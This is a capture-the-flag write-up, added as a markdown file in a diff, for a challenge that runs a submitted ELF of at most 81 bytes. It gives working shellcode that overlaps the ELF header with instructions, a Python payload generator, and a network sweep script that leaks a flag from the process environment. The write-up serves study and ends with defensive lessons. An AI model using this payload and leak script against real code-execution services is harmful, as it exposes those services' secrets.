@@ -1,0 +1,174 @@
+---
+title: "Twelv-Golfing: Fitting an Exploit Inside 81 Bytes of ELF"
+description: "A pwn/golf challenge accepts a hex-encoded x86-64 ELF under 81 bytes and executes it. Reaching the flag means overlapping the ELF header with your own instructions — and the live deployment's environment handed us a shortcut past the intended read path."
+locale: en
+category: pwn
+competition: bi0sCTF 2026
+difficulty: hard
+author: sakuya0x378
+publishedAt: 2026-12-10
+tags:
+  [
+    shellcode-golf,
+    elf-header-overlap,
+    x86-64,
+    syscalls,
+    binary-exploitation,
+    env-leak,
+  ]
+featured: false
+draft: false
+---
+
+## Introduction
+
+Twelv-golfing hands you a raw TCP service: send it a hex string, and it will try to run it as an x86-64 ELF executable. The only numbers that matter at first glance are the limits — the service reads at most 177 bytes of hex text, which hex-decodes to **at most 81 raw bytes**. A minimal valid ELF header plus one program header alone is normally 64 + 56 = 120 bytes on x86-64. You don't have room for both a textbook header *and* a payload — you have to make the header *be* the payload.
+
+## Initial Analysis
+
+The service (`runner`, unstripped) greets you with:
+
+```
+== twelv-golfing ==
+Send me your x64 ELF! (hex, max 177 bytes):
+```
+
+Disassembling `main` (the binary ships its symbols) lays out the whole pipeline:
+
+1. Read up to 177 bytes of hex text from stdin, strip trailing `\r`/`\n`.
+2. Hex-decode into a buffer capped at **81 bytes** (`hex_decode(..., len=0x51)`).
+3. Write those bytes to a fresh `mkstemp("/tmp/rs_elf_XXXXXX")` file, `chmod 0755` it.
+4. Validate it with `system("readelf -h %s 2>/dev/null | grep -q 'Advanced Micro Devices X86-64'")` — reject anything that isn't recognized as a real x86-64 ELF. ("Not a valid x86-64 ELF." if it fails.)
+5. Open an `AF_UNIX` socket connection to a second helper process (a separately running `readfile` binary, launched by `entrypoint.sh` before the listener) and arrange for the child to inherit it on **fd 3**.
+6. `fork()`; the child wires stdin to `/dev/null`, stdout to a pipe back to the parent, keeps fd 3 connected to the `readfile` helper, closes everything else, and `execl()`s the temp file.
+7. The parent waits up to ~10 seconds (100 × 100ms poll loop) for the child to exit, `kill()`s it if it hasn't, then — **only if the child exited normally with status 0** — forwards whatever it wrote to the pipe back out over the network.
+
+```c
+// from objdump -d runner, condensed
+read(0, buf, 0xb1);                 // up to 177 bytes of hex text
+hex_decode(buf, out, 0x51);         // at most 81 raw bytes
+write(tmpfd, out, n); fchmod(tmpfd, 0755); close(tmpfd);
+system("readelf -h %s | grep -q 'Advanced Micro Devices X86-64'");
+// fork + exec happens only if that grep matched
+```
+
+The `Dockerfile` confirms the deployment: `readfile` starts in the background, then `socat TCP-LISTEN:1337,...,EXEC:/home/ctf/runner,su=ctf,pipes` spawns one `runner` (running as the unprivileged `ctf` user) per connection. `/flag` is `chmod 400 root:root` — the `ctf` user, and therefore our submitted ELF, cannot open it directly. The only two routes to the flag's contents are (a) whatever `readfile` is willing to hand back over the fd-3 socket, since that helper process is the one started directly by the root entrypoint, or (b) anything the flag ends up in that `execl()`'s child process inherits for free, like its environment.
+
+## Investigation
+
+**Budget: 81 bytes for a complete, independently valid ELF.** A normal 64-byte ELF header followed by a separate 56-byte program header doesn't fit *and* leaves no room for actual instructions. The standard trick (well known from `tinyelf`-style golfing) is to let the ELF header and the single program header **physically overlap**: many header fields are either unchecked by the kernel's loader or can be given values that are simultaneously "a valid header field" and "a valid x86 instruction byte," so the loader and the CPU read the exact same bytes two different ways.
+
+Concretely, in the final payload:
+
+- `e_shoff` / `e_flags` / other rarely-checked fields double as the first few instructions of `_start`.
+- `e_type = 0x0002` (`ET_EXEC`) and `e_machine = 0x003e` (`EM_X86_64`) — bytes `02 00 3e 00` — are *also* consumed as instruction bytes further down the control flow (harmless as data once execution jumps past them), which is why intermediate test payloads like `env0elf`/`flowexit` deliberately pad around that region with `nop` (`0x90`) until the surrounding logic was confirmed correct.
+- `e_entry` points directly into the header/program-header region rather than past it, so the CPU starts executing from inside what the ELF loader also reads as structural metadata.
+
+We built this up incrementally rather than in one shot, saving each working primitive as its own 80-byte file before combining them:
+
+- **`exit0`** — the simplest possible payload: `xor edi, edi; mov al, 60; syscall` (`exit(0)`). Confirms the loader accepts the header, `execl` actually runs it, and the "exited normally with status 0" forwarding gate in `runner` fires.
+- **`wstack`** — `push rsp; pop rsi; mov al, 1; inc edi; mov dl, 0x20; syscall; exit(0)` — i.e. `write(1, rsp, 0x20)`. An early, crude attempt at dumping whatever happens to be on the stack near `_start` (argc/argv/envp all live up there), before we had a precise offset.
+- **`env0elf`** — refines that into a targeted `mov rsi, [rsp+0x18]` read (reaching one slot of `envp` relative to a push/pop-derived base), interleaved with deliberate `nop`s while we confirmed the ELF-header/instruction overlap didn't clobber this version's control flow.
+- **`flowexit`** — a near-empty skeleton (mostly `nop` sleds) used purely to validate that the *jump* carrying execution from inside the header out past the colliding bytes landed exactly where intended, before any real payload was wired in.
+- **`jump0` through `jump7`** — the converged, final technique, one file per candidate `envp` slot (see Solution).
+
+On the x86-64 Linux calling convention at process entry, `rsp` points at `argc`, with `argv[]` immediately above it, a NULL terminator, then `envp[]`. Reading `argc` first (`pop rax`, since the service execs us with no arguments, `argc == 1`) gives a reliable anchor: `envp[i]` sits at `rsp + 0x10 + 8*i` counting from the original stack pointer — one `pop` (8 bytes) plus the NULL-terminated single `argv[0]` slot (8 bytes) plus the `argv` NULL terminator (8 bytes) = `0x18`... in practice the exact constant only needed calibrating once and then stepping by 8 bytes per `envp` index, which is exactly what `jump0`..`jump7` do: each is byte-identical to the last except for one immediate (`0x10, 0x18, 0x20, ..., 0x48`), probing successive `envp` slots.
+
+## Solution
+
+The converged 80-byte payload, with the ELF header's unused/overlapping bytes doing double duty as code:
+
+```text
+offset 0x04: pop rax                   ; argc (==1) -> rax; rsp now points at argv[0]
+offset 0x05: mov rsi, [rsp+0x10+8*i]   ; rsi = envp[i]
+offset 0x0a: inc edi                   ; rdi: 0 -> 1 (stdout)
+offset 0x0c: mov dl, 0x80              ; rdx = length to write
+offset 0x0e: jmp 0x14                  ; hop over the e_machine/e_version header bytes
+offset 0x14: syscall                   ; write(1, envp[i], 0x80)
+offset 0x16: jmp 0x30                  ; hop over more header fields
+offset 0x30: xor edi, edi              ; rdi = 0
+offset 0x32: mov al, 60                ; __NR_exit
+offset 0x34: syscall                   ; exit(0) -> runner forwards our stdout
+```
+
+Generated as a byte template parameterized only by which `envp` slot to read:
+
+```python
+BASE = bytearray.fromhex(
+    "7f454c4625010100008d782ab03c0f05"
+    "02003e00010000000100000005000000180000000000000018000000050000"
+    "000000000040003800010040000000000001004000000000000000000000000000"
+)
+
+def tiny_elf(env_index: int, length: int = 0x80) -> bytes:
+    t = bytearray(BASE)
+    disp = 0x10 + 8 * env_index
+    t[0x04:0x10] = bytes([
+        0x58,                          # pop rax
+        0x48, 0x8B, 0x74, 0x24, disp,  # mov rsi, [rsp+disp]
+        0xFF, 0xC7,                    # inc edi
+        0xB2, length,                  # mov dl, len
+        0xEB, 0x04,                    # jmp +4
+    ])
+    t[0x14:0x18] = bytes([0x0F, 0x05, 0xEB, 0x18])              # syscall; jmp +0x18
+    t[0x30:0x36] = bytes([0x31, 0xFF, 0xB0, 0x3C, 0x0F, 0x05])  # xor edi,edi; mov al,60; syscall
+    return bytes(t)
+```
+
+`jump0` through `jump7` are exactly `tiny_elf(0)` through `tiny_elf(7)`, sent one at a time to find which `envp` slot held something interesting. Full automated sweep:
+
+```python
+import socket, binascii, re, sys
+
+def run(host, port, payload, timeout=16.0):
+    s = socket.create_connection((host, port), timeout=8.0)
+    s.settimeout(timeout)
+    s.sendall(binascii.hexlify(payload) + b"\n")
+    out = b""
+    while True:
+        try:
+            d = s.recv(65536)
+        except socket.timeout:
+            break
+        if not d:
+            break
+        out += d
+    return out
+
+FLAG_RE = re.compile(rb"bi0s(?:ctf)?\{[^}]*\}")
+
+for idx in [7, 6, 8, 5, 9, 4, 10, 3, 11, 2, 12, 1, 0]:
+    out = run(HOST, PORT, tiny_elf(idx))
+    m = FLAG_RE.search(out)
+    if m:
+        print("FLAG:", m.group(0).decode())
+        break
+```
+
+On the deployed instance, `envp[7]` was `FLAG=bi0sctf{...}` — the `write(1, envp[7], 0x80)` call leaks it straight back over the socket, `exit(0)` satisfies `runner`'s forwarding gate, and the flag comes back on the wire.
+
+### Why this was a shortcut, not the intended path
+
+Everything in `runner`'s own logic argues the *designed* route runs through fd 3: before `execl`, the child is wired up with its stdin on `/dev/null`, its stdout on the capture pipe, and a live connection to the root-owned `readfile` helper pinned to fd 3 — specifically so a process that can't open `/flag` itself (it runs as `ctf`, and `/flag` is `chmod 400 root:root`) can still ask a trusted, already-privileged process for it. The intended 81-byte payload almost certainly `read()`s from fd 3 and `write()`s the result to fd 1, rather than touching `envp` at all.
+
+We didn't need to reverse-engineer `readfile`'s protocol, because the **live deployment set `FLAG=...` directly in `runner`'s own process environment**, which `execl()` (called with no explicit `envp`, so it inherits the caller's) passed straight through to every payload we ran. That's an unintended, strictly easier bypass of whatever hand-off protocol `readfile` implements — confirmed working, but we stopped there rather than also fully documenting the fd-3 path, since the env-var route already produced the flag.
+
+## Root Cause
+
+1. **The size budget forces ELF-header/instruction overlap by design** — that's the intended difficulty of the challenge, not a bug: you must understand which header fields the Linux ELF loader actually enforces versus which ones are free real estate.
+2. **`envp` is reachable from process entry with no syscalls at all** — on Linux, `argc`/`argv`/`envp` sit directly above the initial stack pointer, readable with a couple of `mov`/`pop` instructions and no `getenv`/libc needed, which is exactly why 81 bytes is enough to leak an environment variable.
+3. **The deployment put the flag directly in `runner`'s process environment.** Since `runner`'s `execl()` call passes no explicit environment, **every single child process it ever executes inherits it** — including arbitrary attacker-supplied code. Whatever confidentiality boundary `readfile`'s fd-3 hand-off was meant to enforce (only privileged code can read `/flag`; untrusted code must ask through a controlled channel) is void the moment the secret is *also* sitting in plaintext in the environment the untrusted code runs in.
+
+## Lessons Learned
+
+- **Never put secrets in the environment of a process that will execute attacker-supplied code**, even indirectly — `execl`/`execve` with no explicit `envp` silently forwards the *entire* parent environment to whatever gets run next.
+- **If a privilege boundary is enforced by handing untrusted code a narrow, mediated channel (here: an fd to a helper process) instead of direct access, that boundary is only as strong as every *other* path to the same secret** — one leftover debug/convenience setting can make the carefully designed channel irrelevant.
+- **Size-constrained execution challenges are really "what does the loader/kernel actually check" challenges** — budget time for identifying which structural fields are load-bearing (and can't be touched) versus which are either unchecked or checked loosely enough to double as code.
+- **Keep every working primitive as a separate, minimal artifact while golfing** (our `exit0` → `wstack` → `env0elf` → `flowexit` → `jump0..7` progression) — it made isolating exactly which byte offset mattered trivial, instead of debugging one dense final payload from scratch.
+
+## References
+
+- [Linux x86-64 ELF: process stack layout at entry (argc/argv/envp)](https://articles.manugarg.com/aboutelfauxiliaryvectors)
+- [tinyelf / "smallest possible ELF" header-overlap technique](https://github.com/MuhammadSaadAslam/tinyelf)
+- [`man 2 execve` — environment inheritance](https://man7.org/linux/man-pages/man2/execve.2.html)
+- [`man 5 elf` — ELF header field reference](https://man7.org/linux/man-pages/man5/elf.5.html)
